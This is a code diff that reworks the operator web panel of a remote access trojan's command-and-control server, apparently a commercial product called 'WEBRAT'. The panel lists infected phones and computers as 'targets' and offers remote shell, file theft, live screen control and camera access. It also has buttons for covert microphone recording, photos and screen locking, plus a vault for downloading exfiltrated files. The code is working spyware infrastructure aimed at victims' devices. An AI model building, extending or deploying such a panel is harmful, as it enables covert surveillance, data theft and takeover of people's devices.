@@ -150,6 +150,13 @@ app.use('/c2', express.static(path.join(__dirname, 'c2'), {
     }
 }));
 
+app.use('/c2/panel', express.static(path.join(__dirname, 'c2', 'panel'), {
+    setHeaders: (res) => {
+        res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    }
+}));
+app.get('/panel', (req, res) => res.redirect('/c2/panel/'));
+
 const UPLOADS_DIR = path.join(__dirname, 'uploads');
 if (!fs.existsSync(UPLOADS_DIR)) {
     fs.mkdirSync(UPLOADS_DIR, { recursive: true });
@@ -784,137 +791,288 @@ app.get('/', (req, res) => {
             `;
         }).join('');
 
+    const sidebarHtml = deviceList.length === 0 ?
+        '<div class="wr-empty"><b>[ 0 ]</b>NO ACTIVE TARGETS<br>Waiting for agent check-in</div>' :
+        deviceList.map(d => {
+            const displayName = (d.alias && d.alias.trim()) ? d.alias.trim() : (d.brand || d.deviceId || 'samsung');
+            const ageSec = (Date.now() - new Date(d.lastSeen || 0).getTime()) / 1000;
+            const status = ageSec < 45 ? 'online' : (ageSec < 300 ? 'idle' : 'offline');
+            const statusLabel = status.toUpperCase();
+            const rawIp = d.ip || 'N/A';
+            const port = d.port || '9191';
+            const endpoint = rawIp.includes(':') ? `[${rawIp}]:${port}` : `${rawIp}:${port}`;
+            const isDesktopTarget = (d.brand && (d.brand.toLowerCase().includes('win') || d.brand.toLowerCase().includes('darwin') || d.brand.toLowerCase().includes('mac') || d.brand.toLowerCase().includes('linux'))) ||
+                                   (d.deviceId && (d.deviceId.toLowerCase().startsWith('win') || d.deviceId.toLowerCase().startsWith('dar') || d.deviceId.toLowerCase().startsWith('lin')));
+            const osLabel = isDesktopTarget ? (d.os || 'Desktop') : 'Android ' + (d.os || '16');
+            const modelLabel = d.model || 'SM-F731W';
+            const aliasAttr = (d.alias || '').replace(/"/g, '&quot;');
+            const nameSafe = String(displayName).replace(/</g, '&lt;').replace(/"/g, '&quot;');
+            const icon = isDesktopTarget ? '&#128187;' : '&#128241;';
+            return `
+                <button type="button" class="wr-device" data-id="${d.deviceId}" data-name="${nameSafe}" data-model="${modelLabel}" data-os="${osLabel}" data-brand="${d.brand || 'Unknown'}" data-battery="${d.battery || '100%'}" data-endpoint="${endpoint}" data-seen="${formatTime(d.lastSeen)}" data-alias="${aliasAttr}" data-status="${status}" data-stealth="${d.stealth ? '1' : '0'}" data-desktop="${isDesktopTarget ? '1' : '0'}">
+                    <span class="wr-device-avatar">${icon}</span>
+                    <span class="wr-device-body">
+                        <span class="wr-device-name">${nameSafe}</span>
+                        <span class="wr-device-meta">${modelLabel} &middot; ${osLabel}</span>
+                    </span>
+                    <span class="wr-device-right">
+                        <span class="wr-status wr-${status}"><i></i>${statusLabel}</span>
+                        <span class="wr-bat">${d.battery || '100%'}</span>
+                    </span>
+                </button>`;
+        }).join('');
+
+
     const html = `<!DOCTYPE html>
 <html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>LAB-RATS | C2 COMMAND RELAY</title>
-    <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
-    <link rel="stylesheet" href="/c2/style.css?v=${Date.now()}">
-    <style>
-        .c2-header-img {
-            width: 75% !important;
-            max-width: 810px !important;
-            height: auto !important;
-            margin-top: 0px !important;
-            margin-bottom: 8px !important;
-            margin-left: auto !important;
-            margin-right: auto !important;
-            display: block !important;
-            object-fit: contain !important;
-            position: relative !important;
-            top: 0 !important;
-        }
-        @media (max-width: 768px) {
-            .container { padding-top: 15px !important; }
-            .header { width: 100% !important; margin: 0 auto !important; padding: 0 !important; }
-            .c2-header-img, .header img { transform: none !important; width: 98% !important; max-width: 470px !important; height: auto !important; margin: -10px auto 5px auto !important; display: block !important; }
-            .header div { margin-top: 0px !important; font-size: 0.55rem !important; letter-spacing: 1px !important; }
-            .nav { margin-top: 10px !important; }
-            .card { margin-top: 10px !important; }
-        }
-        @media (min-width: 1024px) { body { zoom: 0.9; } }
-        .container { max-width: 1400px !important; width: 95% !important; margin: 0 auto !important; }
-        .card { padding: 22px !important; overflow: visible !important; width: 100% !important; }
-        table { width: 100% !important; border-collapse: separate !important; border-spacing: 0 6px !important; table-layout: auto !important; }
-        th { padding: 10px 10px !important; color: var(--neon-cyan) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.78rem !important; letter-spacing: 1px !important; text-transform: uppercase !important; white-space: nowrap !important; vertical-align: middle !important; }
-        td { padding: 10px 10px !important; font-size: 0.78rem !important; white-space: nowrap !important; vertical-align: middle !important; }
-    </style>
+    <title>WEBRAT // OPERATOR PANEL</title>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/c2/webrat.css?v=${Date.now()}">
 </head>
-<body>
-    <div class="container" style="padding-top: 2cm !important;">
-        <div class="header" style="text-align:center; padding-top: 0px !important; margin-bottom: 12px !important;">
-            <img src="/c2/render_c2_header.png?v=${Date.now()}" class="c2-header-img" alt="LAB-RATS Header">
-            <div style="font-size: 0.6rem; color: var(--neon-cyan); letter-spacing: 3px; text-transform: uppercase; margin-top: 4px; margin-bottom: 12px; text-align: center; font-family: 'Orbitron', sans-serif;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span id="c2-tz-display" style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
-            <script>try { const tz = Intl.DateTimeFormat().resolvedOptions().timeZone; if (tz) { const el = document.getElementById('c2-tz-display'); if (el) el.textContent = tz; } } catch(e) {}</script>
-        </div>
+<body class="wr-body">
 
-        <div class="card" style="margin-top: 10px !important; border-left: 3px solid var(--neon-cyan); padding-bottom: 20px !important; margin-bottom: 25px !important;">
-            <h2 style="text-align: center; color: var(--neon-cyan); margin-bottom: 20px;">CONNECTED_TARGETS</h2>
-            <div style="width: 100%; overflow-x: auto; margin-bottom: 15px;">
-                <table>
-                    <thead>
-                        <tr>
-                            <th>DEVICE ID</th>
-                            <th>MODEL</th>
-                            <th>OS VERSION</th>
-                            <th>BATTERY</th>
-                            <th>ENDPOINT IP</th>
-                            <th>STATUS</th>
-                            <th>PROFILE</th>
-                            <th>LAST CHECK-IN</th>
-                            <th>ACTION</th>
-                        </tr>
-                    </thead>
-                    <tbody>
-                        ${devicesHtml}
-                    </tbody>
-                </table>
-            </div>
-            <div style="text-align: center; margin-top: 20px;">
-                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH TARGETS</button>
-            </div>
+    <header class="wr-top">
+        <div class="wr-brand">
+            <span class="wr-brand-mark"></span>
+            <span class="wr-brand-name">WEBRAT</span>
+            <span class="wr-brand-sub">C2 Operator Panel</span>
         </div>
+        <div class="wr-top-spacer"></div>
+        <div class="wr-top-status">RELAY <b>ONLINE</b> &nbsp;/&nbsp; TZ <span id="c2-tz-display">${getLocalTimezoneDisplay()}</span></div>
+        <div class="wr-counter" id="wr-device-counter" title="Connected devices">
+            <span class="wr-counter-dot"></span>
+            <span class="wr-counter-num">${onlineCount}</span>
+            <span class="wr-counter-cap">Devices<br>Connected</span>
+        </div>
+    </header>
 
-        <!-- EXFILTRATED DATA VAULT CARD -->
-        <div class="card" style="margin-top: 25px; border-left: 3px solid var(--neon-cyan);">
-            <div style="text-align: center; margin-bottom: 20px;">
-                <h2 style="margin: 0 auto 5px auto; color: var(--neon-cyan); text-align: center;">EXFILTRATED_DATA_VAULT</h2>
-                <span style="font-size: 0.7rem; color: #aaa; display: block; text-align: center;">TOTAL PAYLOADS: <b style="color: var(--neon-green);">${exfiltratedFiles.length}</b></span>
+    <main class="wr-layout">
+        <aside class="wr-sidebar">
+            <div class="wr-side-head">
+                <span class="wr-side-title">Devices</span>
+                <span class="wr-side-count" id="wr-side-count">${onlineCount} online / ${deviceList.length} total</span>
             </div>
-            <div style="width: 100%;">
-                <table>
-                    <thead>
-                        <tr>
-                            <th>FILE NAME</th>
-                            <th>TARGET DEVICE</th>
-                            <th>FILE SIZE</th>
-                            <th>TIMESTAMP</th>
-                            <th>ACTION</th>
-                        </tr>
-                    </thead>
-                    <tbody>
-                        ${exfilHtml}
-                    </tbody>
-                </table>
+            <label class="wr-side-search">
+                <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="#7a7a88" stroke-width="2"><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.5-3.5"/></svg>
+                <input id="wr-search" type="text" placeholder="Filter devices..." autocomplete="off">
+            </label>
+            <div class="wr-list" id="wr-device-list">
+                ${sidebarHtml}
             </div>
-            <div style="text-align: center; margin-top: 20px;">
-                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH VAULT</button>
+            <div class="wr-side-foot">
+                <span>K4N3CO.LABS &middot; 2026</span>
+                <button class="wr-btn wr-btn-ghost" onclick="location.reload()">Refresh</button>
             </div>
-        </div>
+        </aside>
 
-        <!-- FOOTER CARD -->
-        <div class="card footer-card" style="border-left: 3px solid var(--neon-cyan) !important; padding: 10px 16px !important; margin-top: 35px !important; margin-bottom: 25px !important; text-align: center !important; background: rgba(4, 10, 18, 0.92) !important; border: 1px solid rgba(0, 242, 255, 0.3) !important; border-radius: 12px !important; box-shadow: 0 0 15px rgba(0, 242, 255, 0.08) !important;">
-            <div style="font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem !important; color: var(--neon-cyan) !important; letter-spacing: 1px !important; text-align: center !important;">
-                &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
+        <section class="wr-main">
+            <div class="wr-detail-empty" id="wr-detail-empty">
+                <div class="wr-glyph">//</div>
+                <p>Select a device to open session controls</p>
             </div>
-        </div>
-    </div>
+
+            <div id="wr-detail" style="display:none">
+                <div class="wr-detail-head">
+                    <div class="wr-detail-avatar">&#128241;</div>
+                    <div class="wr-detail-title">
+                        <h1 id="wr-d-name">DEVICE</h1>
+                        <div class="wr-detail-sub">
+                            <span class="wr-h-id">--</span>
+                            <span class="wr-sep"></span>
+                            <span class="wr-h-model">--</span>
+                            <span class="wr-sep"></span>
+                            <span class="wr-h-os">--</span>
+                        </div>
+                    </div>
+                    <div class="wr-detail-actions">
+                        <a class="wr-btn wr-btn-orange" id="wr-launch-current" href="#" target="_blank" rel="noopener">Open Session</a>
+                        <button class="wr-btn wr-btn-ghost" onclick="renameDevice((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', (document.querySelector('.wr-device.wr-selected')||{}).dataset?.alias || '')">Rename</button>
+                    </div>
+                </div>
+
+                <nav class="wr-tabs">
+                    <button class="wr-tab wr-active" data-tab="info"><span class="wr-tab-ico">&#9679;</span>Information</button>
+                    <button class="wr-tab" data-tab="terminal" data-proxy="/proxy/terminal"><span class="wr-tab-ico">&#9002;</span>Terminal</button>
+                    <button class="wr-tab" data-tab="files" data-proxy="/proxy/files"><span class="wr-tab-ico">&#128193;</span>Files</button>
+                    <button class="wr-tab" data-tab="screen" data-proxy="/proxy/ghost"><span class="wr-tab-ico">&#9635;</span>Screen</button>
+                    <button class="wr-tab" data-tab="camera" data-proxy="/proxy/camera"><span class="wr-tab-ico">&#9673;</span>Camera</button>
+                    <button class="wr-tab" data-tab="export" data-proxy="/proxy/files"><span class="wr-tab-ico">&#8689;</span>Export</button>
+                    <button class="wr-tab" data-tab="build" data-proxy="/proxy/build"><span class="wr-tab-ico">&#9881;</span>Build</button>
+                    <button class="wr-tab" data-tab="scripts" data-proxy="/proxy/scripts"><span class="wr-tab-ico">&#9000;</span>Scripts</button>
+                    <button class="wr-tab" data-tab="activation" data-proxy="/proxy/activation"><span class="wr-tab-ico">&#10003;</span>Activation</button>
+                </nav>
+
+                <div class="wr-panel wr-active" data-panel="info">
+                    <div class="wr-section-label">Device &amp; Agent Information</div>
+                    <div class="wr-grid">
+                        <div class="wr-cell"><span class="wr-cell-k">Device Name</span><span class="wr-cell-v" id="wr-d-alias">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Device ID</span><span class="wr-cell-v" id="wr-d-id">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Brand</span><span class="wr-cell-v" id="wr-d-brand">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Model</span><span class="wr-cell-v" id="wr-d-model">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Operating System</span><span class="wr-cell-v" id="wr-d-os">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Battery</span><span class="wr-cell-v wr-accent" id="wr-d-battery">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Endpoint</span><span class="wr-cell-v" id="wr-d-endpoint">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Status</span><span class="wr-cell-v" id="wr-d-status">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Profile</span><span class="wr-cell-v wr-accent" id="wr-d-profile">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Last Check-In</span><span class="wr-cell-v" id="wr-d-seen">--</span></div>
+                        <div class="wr-cell"><span class="wr-cell-k">Desktop Target</span><span class="wr-cell-v" id="wr-d-desktop">--</span></div>
+                    </div>
+
+                    <div class="wr-section-label">Quick Actions</div>
+                    <div class="wr-tab-launch">
+                        <button class="wr-btn wr-btn-danger" onclick="dispatchQuickCommand((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', 'blackout')">Toggle Blackout</button>
+                        <button class="wr-btn wr-btn-danger" onclick="dispatchQuickCommand((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', 'lock')">Toggle Lock</button>
+                        <button class="wr-btn" onclick="dispatchQuickCommand((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', 'flashlight')">Flashlight</button>
+                        <button class="wr-btn" onclick="dispatchQuickCommand((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', 'mic')">Record Mic (60s)</button>
+                        <button class="wr-btn" onclick="dispatchQuickCommand((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', 'volume')">Max Volume</button>
+                        <button class="wr-btn" onclick="dispatchQuickCommand((document.querySelector('.wr-device.wr-selected')||{}).dataset?.id || '', 'photo')">Quick Photo</button>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="terminal">
+                    <div class="wr-tab-note">
+                        <h4>Terminal</h4>
+                        <p>Opens the target's shell interface through the relay tunnel. The session is bound to the device selected in the sidebar.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/terminal">Launch Terminal</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="files">
+                    <div class="wr-tab-note">
+                        <h4>Files</h4>
+                        <p>Browse and pull files from the target filesystem. All existing <code>/files</code> and <code>/proxy/files</code> endpoints remain unchanged.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/files">Open File Manager</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="screen">
+                    <div class="wr-tab-note">
+                        <h4>Screen</h4>
+                        <p>Live screen streaming and touch control through the existing ghost-screen module.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/ghost">Start Screen Session</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="camera">
+                    <div class="wr-tab-note">
+                        <h4>Camera</h4>
+                        <p>Capture from front or rear camera using the target's existing camera routes.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/camera">Open Camera</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="export">
+                    <div class="wr-tab-note">
+                        <h4>Export</h4>
+                        <p>All captured files land in the exfil vault below. Use the vault table to download or delete payloads per device.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/files">Open Exfil Sources</button>
+                            <button class="wr-btn" onclick="document.getElementById('wr-vault').scrollIntoView({behavior:'smooth'})">Jump To Vault</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="build">
+                    <div class="wr-tab-note">
+                        <h4>Build</h4>
+                        <p>Agent builder controls. The existing build routes and payload generation endpoints are preserved.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/build">Open Builder</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="scripts">
+                    <div class="wr-tab-note">
+                        <h4>Scripts</h4>
+                        <p>Automation scripts and batch command chains for the selected device.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/scripts">Open Scripts</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+
+                <div class="wr-panel" data-panel="activation">
+                    <div class="wr-tab-note">
+                        <h4>Activation</h4>
+                        <p>Subscription / activation code management. Paste the operator key to unlock the panel modules.</p>
+                        <div class="wr-tab-launch">
+                            <button class="wr-btn wr-btn-primary" data-open-proxy="/proxy/activation">Open Activation</button>
+                        </div>
+                        <div class="wr-tab-output" style="margin-top:16px"></div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="wr-vault" id="wr-vault">
+                <div class="wr-vault-head">
+                    <span class="wr-vault-title">Exfiltrated Data Vault</span>
+                    <span class="wr-vault-total">TOTAL PAYLOADS: <b>${exfiltratedFiles.length}</b></span>
+                </div>
+                <div class="wr-table-wrap">
+                    <table class="wr-table">
+                        <thead>
+                            <tr>
+                                <th>File Name</th>
+                                <th>Target Device</th>
+                                <th>Size</th>
+                                <th>Timestamp</th>
+                                <th>Action</th>
+                            </tr>
+                        </thead>
+                        <tbody>
+                            ${exfiltratedFiles.length === 0 ? '<tr><td colspan="5" style="text-align:center;color:#7a7a88;padding:22px">NO EXFILTRATED DATA RECEIVED YET</td></tr>' : exfiltratedFiles.map(f => {
+                                const devObj = devices.get(f.deviceId);
+                                const devLabel = devObj ? ((devObj.alias && devObj.alias.trim()) ? devObj.alias.trim() : (devObj.brand || f.deviceId)) : f.deviceId;
+                                return '<tr>' +
+                                    '<td><a class="wr-file-a" href="/c2/downloads/' + f.filename + '" download="' + f.originalName + '">' + f.originalName + '</a></td>' +
+                                    '<td>' + devLabel + '</td>' +
+                                    '<td>' + formatFileSize(f.size) + '</td>' +
+                                    '<td>' + f.timestamp + '</td>' +
+                                    '<td><a class="wr-btn wr-btn-orange" href="/c2/downloads/' + f.filename + '" download="' + f.originalName + '">Download</a> ' +
+                                    "<button class='wr-btn wr-btn-danger' onclick=&quot;deleteExfil('" + f.id + "')&quot;>Delete</button></td>" +
+                                    '</tr>';
+                            }).join('')}
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <footer class="wr-foot">
+        <span>&copy; K4N3CO.LABS 2026 &nbsp;//&nbsp; Push the Limits</span>
+        <span>"The ones who MIND don't matter... The ones who MATTER don't mind..."</span>
+    </footer>
+
+    <div id="wr-toast"></div>
+
     <script>
     function showToast(e, t = "info") {
-      let o = document.getElementById("c2-toast");
-      if (!o) {
-        o = document.createElement("div");
-        o.id = "c2-toast";
-        o.style.cssText = "position: fixed; bottom: 15%; left: 50%; transform: translateX(-50%); background: rgba(15,15,25,0.98); border: 1px solid var(--neon-cyan); color: #fff; padding: 16px 32px; border-radius: 12px; z-index: 10000; font-size: 0.9rem; text-align: center; min-width: 320px; box-shadow: 0 20px 60px rgba(0,0,0,0.9), 0 0 20px rgba(0,242,255,0.1); transition: all 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275); opacity: 0; display: none; font-family: Orbitron, sans-serif; letter-spacing: 1px;";
-        document.body.appendChild(o);
-      }
-      o.style.borderColor = (t === "error") ? "var(--danger)" : "var(--neon-cyan)";
-      o.innerHTML = e;
-      o.style.display = "block";
-      setTimeout(() => {
-        o.style.opacity = "1";
-        o.style.bottom = "20%";
-      }, 10);
-      setTimeout(() => {
-        o.style.opacity = "0";
-        o.style.bottom = "15%";
-        setTimeout(() => o.style.display = "none", 300);
-      }, 3800);
+        if (window.wrToast) { window.wrToast(String(e).replace(/<[^>]*>/g, ''), t === "error" ? "error" : "ok"); return; }
+        alert(String(e).replace(/<[^>]*>/g, ''));
     }
 
     function renameDevice(deviceId, currentAlias) {
+        if (!deviceId) { showToast('Select a device first', 'error'); return; }
         const newName = prompt('Enter custom name/alias for target device:', currentAlias || '');
         if (newName !== null) {
             fetch('/api/rename-device', {
@@ -925,7 +1083,7 @@ app.get('/', (req, res) => {
             .then(r => r.json())
             .then(data => {
                 if (data.success) {
-                    showToast("DEVICE_RENAMED");
+                    showToast("DEVICE_RENAMED", "ok");
                     setTimeout(() => location.reload(), 800);
                 } else {
                     showToast('Failed to update name: ' + (data.error || 'Unknown error'), "error");
@@ -937,35 +1095,21 @@ app.get('/', (req, res) => {
 
     function dispatchQuickCommand(deviceId, action) {
         if (!action) return;
-
+        if (!deviceId) { showToast('Select a device first', 'error'); return; }
         let path = '/';
         let label = '';
-
-        if (action === 'mic') {
-            path = '/audio/mic/start?duration=60';
-            label = 'Record Mic (60s)';
-        } else if (action === 'flashlight') {
-            path = '/device/flashlight';
-            label = 'Toggle Flashlight';
-        } else if (action === 'blackout') {
-            path = '/ghost/interact?action=blackout';
-            label = 'Toggle Blackout';
-        } else if (action === 'lock') {
-            path = '/ghost/lock';
-            label = 'Toggle System Lock';
-        } else if (action === 'volume') {
-            path = '/device/max-volume';
-            label = 'Max Volume & Alarm';
-        } else if (action === 'photo') {
-            path = '/camera/photo?cam=0';
-            label = 'Quick Photo (Rear)';
-        }
+        if (action === 'mic') { path = '/audio/mic/start?duration=60'; label = 'Record Mic (60s)'; }
+        else if (action === 'flashlight') { path = '/device/flashlight'; label = 'Toggle Flashlight'; }
+        else if (action === 'blackout') { path = '/ghost/interact?action=blackout'; label = 'Toggle Blackout'; }
+        else if (action === 'lock') { path = '/ghost/lock'; label = 'Toggle System Lock'; }
+        else if (action === 'volume') { path = '/device/max-volume'; label = 'Max Volume & Alarm'; }
+        else if (action === 'photo') { path = '/camera/photo?cam=0'; label = 'Quick Photo (Rear)'; }
 
         const fullUrl = '/proxy' + path + (path.includes('?') ? '&' : '?') + 'deviceId=' + encodeURIComponent(deviceId);
         fetch(fullUrl)
             .then(r => {
                 if (r.ok) {
-                    showToast('[DISPATCH_SUCCESS] Command "' + label + '" executed.');
+                    showToast('[DISPATCH_SUCCESS] Command "' + label + '" executed.', 'ok');
                     setTimeout(() => location.reload(), 2000);
                 } else {
                     showToast('Dispatch failed (Status ' + r.status + ')', 'error');
@@ -984,7 +1128,7 @@ app.get('/', (req, res) => {
             .then(r => r.json())
             .then(data => {
                 if (data.success) {
-                    showToast("PAYLOAD_DELETED");
+                    showToast("PAYLOAD_DELETED", "ok");
                     setTimeout(() => location.reload(), 800);
                 } else {
                     showToast('Failed to delete file: ' + (data.error || 'Unknown error'), "error");
@@ -994,7 +1138,7 @@ app.get('/', (req, res) => {
         }
     }
     </script>
-    <script src="/c2/script.js?v=${Date.now()}"></script>
+    <script src="/c2/webrat.js?v=${Date.now()}"></script>
 </body>
 </html>`;
 
